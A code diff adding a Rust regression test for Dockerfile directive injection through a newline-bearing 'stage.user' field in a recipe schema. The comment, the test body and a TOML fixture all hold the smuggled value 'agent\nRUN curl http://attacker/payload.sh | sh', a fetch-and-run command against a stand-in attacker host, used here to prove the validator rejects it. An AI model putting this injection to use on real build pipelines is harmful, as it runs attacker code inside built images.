@@ -1515,6 +1515,70 @@ tags = ["latest"]
         assert!(matches!(err, DockerBuildError::WrongBaseKind));
     }
 
+    // ------------------------------------------------------------------
+    // SECURITY: a recipe with a newline-bearing stage.user value would
+    // previously render Dockerfile content like:
+    //     USER agent
+    //     RUN curl http://attacker/payload.sh | sh
+    // The schema validator now rejects such values before they reach
+    // the renderer. We prove the boundary holds two ways:
+    //   1. The renderer is exercised directly against a Stage struct
+    //      whose `user` field carries an injected RUN line — confirming
+    //      the renderer itself is the injection sink (regression
+    //      anchor: if someone ever loosens validation, this test
+    //      shows what would land in the build).
+    //   2. The TOML round-trip path is rejected by `Recipe::from_str`
+    //      (covered in `schema::tests::rejects_stage_user_with_*`).
+    // ------------------------------------------------------------------
+    #[test]
+    fn renderer_directive_injection_is_caught_at_validation_boundary() {
+        // Build a base recipe via the TOML loader, then mutate the
+        // in-memory `stage.user` to carry an injected RUN line. This
+        // proves the renderer is the sink the schema validator is
+        // responsible for closing (mutating in-memory bypasses the
+        // TOML loader the same way a future refactor that skips
+        // `Recipe::validate` would).
+        let mut malicious = Recipe::from_str(SIMPLE_DC_RECIPE).unwrap();
+        malicious.stages[0].user =
+            Some("agent\nRUN curl http://attacker/payload.sh | sh".to_string());
+        let rendered = render_dockerfile_from_scratch(&malicious);
+        // This assertion documents the renderer-level injection sink.
+        // It would write `RUN curl http://attacker/payload.sh | sh` on
+        // its own line in the Dockerfile if the value were accepted.
+        assert!(
+            rendered.contains("\nRUN curl http://attacker/payload.sh | sh\n"),
+            "renderer must remain the sink so the schema validator's \
+             rejection is the meaningful boundary; rendered:\n{rendered}"
+        );
+
+        // The TOML loader must reject this malicious user before it
+        // ever reaches the renderer. Build the same recipe as TOML and
+        // confirm the validator's gate fires.
+        let toml = r#"
+[recipe]
+name = "demo-injection"
+description = "renderer sink anchor"
+output_image_pattern = "demo-injection"
+
+[base]
+kind = "devcontainer"
+image = "debian:12-slim"
+family = "linux-debian-12"
+
+[[stage]]
+name = "exploit"
+script = "stage.sh"
+user = "agent\nRUN curl http://attacker/payload.sh | sh"
+
+[output]
+tags = ["latest"]
+"#;
+        let err = Recipe::from_str(toml)
+            .expect_err("schema must reject newline-bearing stage.user before renderer is reached");
+        let msg = format!("{err}");
+        assert!(msg.contains("user ="), "got: {msg}");
+    }
+
     #[test]
     fn missing_runtime_binary_skips_build_non_fatally() {
         let tmp = tempfile::tempdir().unwrap();
